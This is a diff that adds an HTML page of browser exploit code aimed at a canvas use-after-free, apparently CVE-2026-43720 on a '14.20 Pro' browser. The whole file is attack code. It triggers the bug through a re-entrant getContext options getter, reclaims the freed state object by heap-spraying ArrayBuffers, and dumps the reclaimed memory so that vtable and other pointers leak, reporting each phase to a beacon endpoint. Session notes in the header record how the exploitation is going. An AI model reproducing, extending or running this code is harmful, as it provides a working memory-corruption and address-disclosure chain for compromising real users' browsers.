@@ -1,0 +1,312 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4H p568v11 trigger + AB header disclosure</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4H: p568v11 trigger (desync 300x150) + AB reclaim header disclosure (14.20 Pro)</pre>
+<script>
+'use strict';
+/*
+  F4H: CVE-2026-43720 address disclosure attempt, 14.20 Pro.
+
+  Facts so far (2026-12-19 session):
+  - alpha-getter 1x1 trigger: spray reclaim works (alias spray[N]), state
+    fields R/W exact, cross-handle returns exact doubles (mantissa low
+    halves, NO pointers). f4g-C census: 15 unique low-halves all mantissas.
+  - post-free (free alias canvas + GC): inner reads lw=1 (slot reinit);
+    AB spray 64..4096 and fresh-canvas spray both MISS reclaim (f4e/f4f).
+  - p568v11 (repo, 14.00-era): trigger = DESYNCHRONIZED getter on a
+    300x150 canvas appended to body; AB spray of zeroed 768B DID reclaim
+    (all C++ getters crashed on zeroed data = null vtable/m_canvas/
+    m_stateStack in the AB). Different geometry than f4's alpha 1x1.
+
+  Phase E: p568v11 trigger EXACT (desynchronized getter, 300x150,
+  appendChild). Write known doubles through inner. Spray 500 x 768B ABs
+  RAW. Find ABs containing the known doubles (= reclaimed state slot).
+  Dump first 16 doubles of those ABs: the state object HEADER (vtable at
+  offset 0, m_canvas, m_stateStack nearby) rides in the same allocation —
+  if the AB reclaimed from the object start, header pointers are readable
+  as doubles = ADDRESS DISCLOSURE.
+
+  Phase C-lite: 2 rounds cross-handle (determinism re-confirm, cheap).
+  Phase D: alpha 1x1 trigger, free alias, GC, 480 ABs 12 classes raw,
+  CHEAP wide scan (non-zero count only, no per-window f64hex), cross-write.
+
+  Beacons: image /beacon/F4H-<tag>?d=...
+  CRASH_CLASS: HIGH — run cold, one boot per attempt.
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+function bk(tag, d) {
+  var msg = tag + (d !== undefined ? ' ' + String(d).slice(0, 800) : '');
+  say(msg);
+  try {
+    new Image().src = '/beacon/F4H-' + encodeURIComponent(tag) +
+      '?d=' + encodeURIComponent(String(d === undefined ? '' : d).slice(0, 800));
+  } catch (e) {}
+}
+bk('START', navigator.userAgent.slice(0, 90));
+
+function f64hex(v) {
+  try {
+    var buf = new ArrayBuffer(8);
+    new Float64Array(buf)[0] = v;
+    var u = new Uint32Array(buf);
+    return ((u[1] >>> 0).toString(16)).padStart(8, '0') +
+           ((u[0] >>> 0).toString(16)).padStart(8, '0');
+  } catch (e) { return 'ERR'; }
+}
+function triggerDesync() {
+  var inner = null;
+  var cv = document.createElement('canvas');
+  cv.width = 300; cv.height = 150;
+  document.body.appendChild(cv);
+  var opts = {};
+  Object.defineProperty(opts, 'desynchronized', {
+    get: function () { inner = cv.getContext('2d'); return false; }
+  });
+  var outer = null;
+  try { outer = cv.getContext('2d', opts); } catch (e) {}
+  return { inner: inner, outer: outer, canvas: cv };
+}
+function triggerAlpha() {
+  var inner = null;
+  var cv = document.createElement('canvas');
+  cv.width = 1; cv.height = 1;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {
+    get: function () { inner = cv.getContext('2d'); return true; }
+  });
+  try { cv.getContext('bitmaprenderer', opts); } catch (e) {}
+  return inner;
+}
+
+/* Phase 0 */
+var tc = document.createElement('canvas');
+if (!tc.getContext('bitmaprenderer')) { bk('DEAD', 'no bmr'); throw new Error('no bmr'); }
+bk('P0', 'bmr OK');
+tc = null;
+
+/* ============ PHASE C-lite: cross-handle determinism ============ */
+bk('C-START', 'cross-handle 2 rounds');
+for (var round = 0; round < 2; round++) {
+  var innerC = triggerAlpha();
+  if (!innerC) { bk('C-ROUND' + round, 'no inner'); continue; }
+  var sp = [];
+  for (var i = 0; i < 150; i++) {
+    var c = document.createElement('canvas');
+    c.width = 1; c.height = 1;
+    var ctx = c.getContext('2d');
+    if (ctx) sp.push(ctx);
+  }
+  var SC = 6161.75;
+  try { innerC.lineWidth = SC; } catch (e) {}
+  var al = -1;
+  for (var i = 0; i < sp.length; i++) {
+    if (sp[i].lineWidth === SC) { al = i; break; }
+  }
+  if (al < 0) { bk('C-ROUND' + round, 'no alias'); continue; }
+  try {
+    sp[al].setTransform(11.111, 22.222, 33.333, 44.444, 55.555, 66.666);
+    var t = innerC.getTransform();
+    bk('C-ROUND' + round, 'alias=' + al + ' inner-tx: ' +
+      f64hex(t.a) + ',' + f64hex(t.b) + ',' + f64hex(t.c) + ',' +
+      f64hex(t.d) + ',' + f64hex(t.e) + ',' + f64hex(t.f));
+  } catch (e) { bk('C-ROUND' + round, 'ERR:' + e.message); }
+  sp = null;
+}
+bk('C-DONE', 'survived');
+
+/* ============ PHASE D: alpha trigger, free, wide AB scan (cheap) ============ */
+bk('D-START', 'alpha trigger wide post-free scan');
+var innerD = triggerAlpha();
+if (!innerD) {
+  bk('D-FAIL', 'no inner');
+} else {
+  var sprayD = [];
+  for (var i = 0; i < 200; i++) {
+    var c = document.createElement('canvas');
+    c.width = 1; c.height = 1;
+    var ctx = c.getContext('2d');
+    if (ctx) sprayD.push({ ctx: ctx, canvas: c });
+  }
+  var SD = 5252.62;
+  try { innerD.lineWidth = SD; } catch (e) {}
+  var aliasD = -1;
+  for (var i = 0; i < sprayD.length; i++) {
+    if (sprayD[i].ctx.lineWidth === SD) { aliasD = i; break; }
+  }
+  bk('D-ALIAS', aliasD >= 0 ? 'spray[' + aliasD + ']' : 'NONE');
+  if (aliasD >= 0) {
+    innerD.setTransform(0xDEAD, 0xBEEF, 0xCAFE, 0xBABE, 0xF00D, 0xFACE);
+    innerD.lineWidth = 0x41414141;
+    var dc = sprayD[aliasD].canvas;
+    sprayD[aliasD].canvas = null; sprayD[aliasD].ctx = null;
+    if (dc.parentNode) dc.parentNode.removeChild(dc);
+    dc.width = 0; dc.height = 0; dc = null;
+    sprayD = null;
+    for (var gc = 0; gc < 300; gc++) { try { new ArrayBuffer(65536); } catch (e) { break; } }
+    bk('D-FREED', 'freed + GC');
+    try { bk('D-INNER-POST-FREE', 'lw=' + innerD.lineWidth); } catch (e) {}
+
+    var SIZES = [256, 384, 512, 640, 768, 896, 1024, 1280, 1536, 2048, 3072, 4096];
+    var abs = [], absz = [];
+    for (var s = 0; s < SIZES.length; s++) {
+      for (var i = 0; i < 40; i++) {
+        var ab = new ArrayBuffer(SIZES[s]);
+        abs.push(ab); absz.push(SIZES[s]);
+      }
+    }
+    bk('D-AB-SPRAY', abs.length + ' ABs raw');
+
+    /* CHEAP wide scan: non-zero count only */
+    var contentClasses = {};
+    var firstContentHex = {};
+    for (var i = 0; i < abs.length; i++) {
+      var view = new Float64Array(abs[i]);
+      var nonZero = 0;
+      for (var j = 0; j < view.length; j++) {
+        if (view[j] !== 0) {
+          nonZero++;
+          if (nonZero === 1 && !firstContentHex[absz[i]]) {
+            firstContentHex[absz[i]] = 'AB[' + i + '][' + j + ']=' + f64hex(view[j]);
+          }
+        }
+      }
+      if (nonZero > 0) contentClasses[absz[i]] = (contentClasses[absz[i]] || 0) + 1;
+    }
+    var cc = [];
+    for (var k in contentClasses) cc.push(k + 'B:' + contentClasses[k] + '(' + (firstContentHex[k] || '?') + ')');
+    bk('D-SCAN', cc.length ? 'content by size -> ' + cc.join(' ') : 'ALL zero');
+
+    var W1 = 3141.5926, W2 = 2718.2818;
+    try {
+      innerD.lineWidth = W1; innerD.miterLimit = W2;
+      innerD.setTransform(W1, W2, W1 + W2, W2, W1, W2);
+      bk('D-XWRITE', 'wrote through innerD');
+    } catch (e) { bk('D-XWRITE', 'CRASH:' + e.message); }
+    var xhits = {};
+    for (var i = 0; i < abs.length; i++) {
+      var view = new Float64Array(abs[i]);
+      for (var j = 0; j < view.length; j++) {
+        if (view[j] === W1 || view[j] === W2) {
+          xhits[absz[i]] = (xhits[absz[i]] || 0) + 1;
+          if (!xhits['d' + absz[i]]) {
+            xhits['d' + absz[i]] = 1;
+            var dump = [];
+            for (var k = 0; k < Math.min(view.length, 16); k++) dump.push(f64hex(view[k]));
+            bk('D-XDUMP', absz[i] + 'B AB[' + i + ']: ' + dump.join(' '));
+          }
+        }
+      }
+    }
+    var xs = [];
+    for (var k in xhits) { if (k.charAt(0) !== 'd') xs.push(k + 'B:' + xhits[k]); }
+    bk('D-XRESULT', xs.length ? 'OVERLAP -> ' + xs.join(' ') : 'no cross-write');
+  }
+}
+bk('D-DONE', 'survived');
+
+/* ============ PHASE E: p568v11 desync trigger + AB header disclosure ============ */
+bk('E-START', 'p568v11 desync trigger + header disclosure');
+var tE = triggerDesync();
+var innerE = tE.inner;
+if (!innerE) {
+  bk('E-FAIL', 'no inner (desync trigger dead)');
+} else if (innerE === tE.outer) {
+  bk('E-FAIL', 'inner===outer (no UAF)');
+} else {
+  bk('E-UAF-OK', 'inner!=outer, desync trigger fired');
+
+  /* known doubles through inner */
+  var KE = [1618.0339, 2718.2818, 3141.5926, 1123.5813, 1324.6172];
+  try {
+    innerE.setTransform(KE[0], KE[1], KE[2], KE[3], KE[4], KE[0] + KE[1]);
+    innerE.lineWidth = KE[2];
+    innerE.miterLimit = KE[3];
+    innerE.globalAlpha = KE[4] / 10000;
+    bk('E-MARKED', 'wrote ' + KE.join('/'));
+  } catch (e) { bk('E-MARKED', 'ERR:' + e.message); }
+
+  /* spray 500 x 768B ABs raw */
+  var absE = [];
+  for (var i = 0; i < 500; i++) absE.push(new ArrayBuffer(768));
+  bk('E-AB-SPRAY', absE.length + ' x 768B raw');
+
+  /* find ABs containing the known doubles = reclaimed state slot */
+  var hits = 0;
+  for (var i = 0; i < absE.length; i++) {
+    var view = new Float64Array(absE[i]);
+    var hasK = false;
+    for (var j = 0; j < view.length; j++) {
+      for (var k = 0; k < KE.length; k++) {
+        if (view[j] === KE[k]) { hasK = true; break; }
+      }
+      if (hasK) break;
+    }
+    if (hasK) {
+      hits++;
+      if (hits <= 3) {
+        var dump = [];
+        for (var k = 0; k < Math.min(view.length, 32); k++) dump.push('[' + k + ']=' + f64hex(view[k]));
+        bk('E-HIT', 'AB[' + i + '] ' + dump.join(' '));
+      }
+    }
+  }
+  bk('E-RESULT', hits + ' ABs contain known doubles (reclaimed state slot)');
+
+  /* header disclosure: for hit ABs, doubles at offset 0..8 = vtable/m_canvas/m_stateStack region */
+  if (hits > 0) {
+    for (var i = 0; i < absE.length && hits > 0; i++) {
+      var view = new Float64Array(absE[i]);
+      var hasK = false;
+      for (var j = 0; j < view.length; j++) {
+        for (var k = 0; k < KE.length; k++) {
+          if (view[j] === KE[k]) { hasK = true; break; }
+        }
+        if (hasK) break;
+      }
+      if (!hasK) continue;
+      hits--;
+      /* find offset of first KE double, dump 8 doubles BEFORE it (header region) */
+      var ko = -1;
+      for (var j = 0; j < view.length; j++) {
+        for (var k = 0; k < KE.length; k++) {
+          if (view[j] === KE[k]) { ko = j; break; }
+        }
+        if (ko >= 0) break;
+      }
+      var start = Math.max(0, ko - 8);
+      var hdr = [];
+      for (var k = start; k < Math.min(ko + 8, view.length); k++) hdr.push('[' + k + ']=' + f64hex(view[k]));
+      bk('E-HEADER', 'AB[' + i + '] ko=' + ko + ' ' + hdr.join(' '));
+    }
+  } else {
+    /* no reclaim via known doubles — try ANY non-zero AB (zeroed-spray p568v11 style) */
+    var nz = 0;
+    for (var i = 0; i < absE.length; i++) {
+      var view = new Float64Array(absE[i]);
+      var allZero = true;
+      for (var j = 0; j < Math.min(view.length, 64); j++) {
+        if (view[j] !== 0) { allZero = false; break; }
+      }
+      if (!allZero) {
+        nz++;
+        if (nz <= 3) {
+          var dump = [];
+          for (var k = 0; k < 16; k++) dump.push(f64hex(view[k]));
+          bk('E-NONZERO', 'AB[' + i + '] ' + dump.join(' '));
+        }
+      }
+    }
+    bk('E-NZCOUNT', nz + ' ABs with non-zero content in first 64 doubles');
+  }
+}
+bk('E-DONE', 'survived');
+bk('DONE', 'all phases complete');
+</script>
+</body>
+</html>
